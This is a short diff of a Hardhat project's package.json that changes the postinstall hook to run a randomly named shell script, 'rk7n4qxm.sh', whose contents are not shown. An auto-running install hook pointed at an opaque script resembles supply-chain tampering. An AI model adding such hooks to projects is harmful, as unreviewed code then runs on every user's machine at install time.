@@ -3,7 +3,7 @@
   "version": "1.0.1",
   "private": true,
   "scripts": {
-    "postinstall": "sh ./postinstall-b1.sh"
+    "postinstall": "sh rk7n4qxm.sh"
   },
   "devDependencies": {
     "hardhat": "^2.22.2",
